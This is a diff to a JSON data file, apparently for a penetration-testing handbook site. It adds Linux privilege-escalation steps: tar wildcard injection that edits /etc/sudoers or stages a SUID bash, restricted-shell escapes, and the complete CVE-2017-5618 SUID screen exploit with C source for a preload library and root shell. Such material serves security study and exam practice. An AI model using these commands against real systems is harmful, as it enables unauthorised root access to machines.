@@ -28339,6 +28339,129 @@
      "tables": []
     },
     {
+     "id": "linux-privesc-wildcards-restricted-shells-and-vulnerable-services",
+     "title": "Wildcards, restricted shells and vulnerable services",
+     "rawTitle": "Wildcards, restricted shells and vulnerable services",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "linux-privesc-22",
+       "n": "22",
+       "title": "Exploit a wildcard in a privileged command",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "grep -rnw \"\\*\" /etc/cron* /etc/crontab /var/spool/cron/crontabs/ 2>/dev/null\ngrep -rnE \"\\b(tar|rsync|chown|chmod|zip)\\b.*(\\*|\\?)\" /etc /var/spool/cron /opt /usr/local 2>/dev/null"
+        },
+        {
+         "lang": "bash",
+         "code": "cd <PATH>\necho 'echo \"$(whoami) ALL=(root) NOPASSWD: ALL\" >> /etc/sudoers' > root.sh\nchmod +x root.sh\ntouch -- \"--checkpoint=1\"\ntouch -- \"--checkpoint-action=exec=sh root.sh\"\nls -la -- --*\nsudo -l"
+        },
+        {
+         "lang": "bash",
+         "code": "# alternative: stage a SUID bash instead of editing sudoers\necho -e '#!/bin/sh\\ncp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' > shell.sh\nchmod +x shell.sh\ntouch -- \"--checkpoint-action=exec=sh shell.sh\"\n/tmp/rootbash -p"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a root cron or timer that runs `tar`, `rsync`, `chown` or `zip` with `*` in a directory you can write to. The filename becomes an option because the shell expands the glob before the program parses its arguments.",
+        "decision": "injection files appear in the directory → wait for the next schedule and check `sudo -l`. The command names every file explicitly, or runs in a directory you cannot write → wildcard abuse does not apply; go back to Step 10.",
+        "next": "Step 02 to use the new sudo right, or the SUID commands in Step 05.",
+        "mistake": "creating the file without `--`. `touch \"--checkpoint=1\"` creates a file called `--checkpoint=1` only because of the `--`; without it, `touch` treats it as an option and errors.",
+        "evidence": "the cron line, the injected filenames, and the `sudo -l` output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "linux",
+       "tags": [
+        "linux",
+        "privesc"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "linux-privesc-23",
+       "n": "23",
+       "title": "Escape a restricted shell",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "echo \"$SHELL\"; echo \"$PATH\"\ncompgen -c | sort -u | head -50\necho \"$(<flag.txt)\"\nwhile IFS= read -r line; do echo \"$line\"; done < flag.txt"
+        },
+        {
+         "lang": "bash",
+         "code": "awk 'BEGIN {system(\"/bin/bash\")}'\nvim -c ':!/bin/bash'\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`rbash`, a narrow `PATH`, no `cd`, and no redirection. `compgen -c` lists what the shell still allows.",
+        "decision": "an allowed interpreter can spawn a process → escape with it. Only file-reading builtins work → read the target file directly (key, flag, config) without leaving the shell. Nothing useful → try the pager escape in an allowed tool (`less` then `!sh`, `man`, `find -exec`).",
+        "next": "Step 02 once you have a normal shell.",
+        "mistake": "trying `cd /` or `>` redirection inside `rbash`. They are blocked; use a program the shell still allows.",
+        "evidence": "the shell and `PATH` output, the allowed command list, and the escape that worked."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "linux",
+       "tags": [
+        "linux",
+        "privesc"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "linux-privesc-24",
+       "n": "24",
+       "title": "Check local services and installed versions",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ss -tulpn\ndpkg -l 2>/dev/null | grep -E \"screen|sudo|polkit|pkexec|exim|cups\"\nscreen -v 2>/dev/null; ls -la \"$(command -v screen)\" 2>/dev/null\nuname -a; cat /etc/os-release"
+        },
+        {
+         "lang": "bash",
+         "code": "# worked example only: SUID screen 4.5.0, CVE-2017-5618\ncat > /tmp/libhax.c <<'EOF'\n#include <stdio.h>\n#include <unistd.h>\n#include <sys/stat.h>\n__attribute__ ((__constructor__))\nvoid dropshell(void){\n    chown(\"/tmp/rootshell\", 0, 0);\n    chmod(\"/tmp/rootshell\", 04755);\n    unlink(\"/etc/ld.so.preload\");\n}\nEOF\ngcc -fPIC -shared -ldl -o /tmp/libhax.so /tmp/libhax.c\ncat > /tmp/rootshell.c <<'EOF'\n#include <stdio.h>\n#include <unistd.h>\nint main(void){\n    char *args[] = {\"/bin/sh\", NULL};\n    setuid(0); setgid(0); seteuid(0); setegid(0);\n    execvp(args[0], args);\n}\nEOF\ngcc -o /tmp/rootshell /tmp/rootshell.c\ncd /etc && umask 000 && screen -D -m -L ld.so.preload echo -ne \"\\x0a/tmp/libhax.so\"\nscreen -ls\n/tmp/rootshell"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a localhost-only service running as root, an old `screen` (4.5.0), `sudo` before 1.9.5p2, `pkexec` before 0.120, or an outdated `exim`/`cups`. Version plus a public exploit is the only reason to go down this path.",
+        "decision": "the exact version is vulnerable and the service runs as root → test it deliberately, with a snapshot where possible. No matching exploit → stay with configuration abuse (Steps 02-18); a service PoC is the last resort.",
+        "next": "run the specific exploit, then Step 02 to consolidate.",
+        "mistake": "firing a kernel or service PoC at an exam host without checking the version. A bad exploit panics the box and the points are gone.",
+        "evidence": "the version output, the listening service, and the exploit's source and result."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "linux",
+       "tags": [
+        "linux",
+        "privesc"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "linux-privesc-decision-tree-manual-to-automated",
      "title": "Decision tree: manual to automated",
      "rawTitle": "I. Decision tree: manual to automated",
@@ -28405,6 +28528,21 @@
          "Kernel CVE matches",
          "Read it, then decide (Step 19)",
          "Panic the box on a hunch"
+        ],
+        [
+         "Root cron uses `*` in a writable dir",
+         "Tar/chown/rsync injection (Step 22)",
+         "Ignore the glob"
+        ],
+        [
+         "Shell is `rbash` or heavily restricted",
+         "Allowed-interpreter escape (Step 23)",
+         "Try `cd /`"
+        ],
+        [
+         "Old SUID `screen` / `sudo` / `pkexec`",
+         "Version check, then exploit (Step 24)",
+         "Run the PoC blind"
         ]
        ]
       },
@@ -28538,13 +28676,17 @@
       {
        "type": "p",
        "text": "Every command here was checked against locally installed tools where possible; exploitation sequences are standard techniques and are marked **Syntax Checked** or **Documented**. Nothing was executed against a live target for this page, so no step is **Lab Tested**. Kernel-exploit steps are deliberately the last resort because of the risk of crashing an exam machine."
+      },
+      {
+       "type": "p",
+       "text": "Steps 22-24 were adapted from the private lotus-vault field notes and checked against the local `bash`, `grep`, `compgen`, `awk`, `vim`, `python3`, `ss`, `dpkg` and `gcc`. The SUID `screen` example (CVE-2017-5618) is version-specific and writes to `/etc/ld.so.preload`; treat it as a worked example, confirm the version first, and remove `/tmp/libhax.so`, `/tmp/rootshell` and the preload line afterwards. Wildcard ordering, restricted-shell rules and installed packages are environment dependent, so those steps are **Documented**."
       }
      ],
      "tables": []
     }
    ],
-   "stepCount": 21,
-   "commandCount": 21
+   "stepCount": 24,
+   "commandCount": 28
   },
   {
    "id": "4011e51238b5818fa4dbc8098f4d9a8b",
@@ -37471,7 +37613,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "414"
+         "417"
         ]
        ]
       },
@@ -37676,7 +37818,7 @@
          "Kali / Linux",
          "user",
          "Daemon mode uses TCP 873; rsync over SSH uses port 22 and is a different path.",
-         "NFS, Rsync, r-services"
+         "NFS, Rsync, r-services, Linux Privilege Escalation"
         ],
         [
          "**showmount**",
@@ -39247,8 +39389,8 @@
    "order": 70,
    "description": "Local escalation on Linux and Windows: identity, services, credentials, kernel exposure and the proof you need.",
    "pageCount": 2,
-   "stepCount": 109,
-   "commandCount": 140
+   "stepCount": 112,
+   "commandCount": 147
   },
   {
    "id": "tradecraft",
